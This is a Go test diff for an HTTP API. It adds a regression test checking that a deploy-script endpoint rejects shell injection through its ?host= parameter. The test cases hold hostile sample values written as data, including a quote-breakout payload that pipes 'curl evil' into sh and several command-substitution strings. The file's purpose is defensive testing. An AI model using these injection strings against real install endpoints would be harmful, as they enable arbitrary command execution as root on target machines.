@@ -3,6 +3,7 @@ package httpapi
 import (
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"strings"
 	"testing"
 
@@ -65,5 +66,48 @@ func TestDeployScriptRawTokenWithoutDeploy(t *testing.T) {
 	}
 	if !strings.Contains(body, `"use_tls": 0`) {
 		t.Fatal("无 deploy 配置时 TLS 默认应为关闭")
+	}
+}
+
+// TestDeployScriptRawRejectsHostInjection 公开端点的 ?host= 会被原样内插进
+// root 安装脚本的双引号 shell 字符串与未引号 heredoc JSON——带引号/命令
+// 替换字符的 host 是脚本注入向量（诱导目标机 curl|sh 一个带恶意 host 的
+// 真实服务端链接，任意命令以 root 执行）。必须白名单拒绝（400），
+// 合法主机名/IPv4/IPv6 不受影响。
+func TestDeployScriptRawRejectsHostInjection(t *testing.T) {
+	s := &Server{}
+	for _, tc := range []struct {
+		name   string
+		host   string
+		wantOK bool
+	}{
+		{"inject-quote", `x";curl evil|sh;"`, false},
+		{"inject-backtick", "`id`", false},
+		{"inject-cmdsub", "$(id)", false},
+		{"inject-semicolon", "1.2.3.4;id", false},
+		{"inject-space", "1.2 3.4", false},
+		{"inject-var", "$HOME", false},
+		{"valid-ipv4", "192.0.2.10", true},
+		{"valid-dns", "node-1.example.com", true},
+		{"valid-ipv6", "fe80::1", true},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			rec := httptest.NewRecorder()
+			req := httptest.NewRequest(http.MethodGet,
+				"/api/deploy/script.sh?host="+url.QueryEscape(tc.host), nil)
+			s.handleDeployScriptRaw(rec, req)
+			if tc.wantOK {
+				if rec.Code != http.StatusOK {
+					t.Fatalf("合法 host=%q 应 200，实际 %d", tc.host, rec.Code)
+				}
+				return
+			}
+			if rec.Code != http.StatusBadRequest {
+				t.Fatalf("注入 host=%q 应 400 拒绝，实际 %d", tc.host, rec.Code)
+			}
+			if strings.Contains(rec.Body.String(), "evil") {
+				t.Fatal("注入内容不得进入响应体")
+			}
+		})
 	}
 }
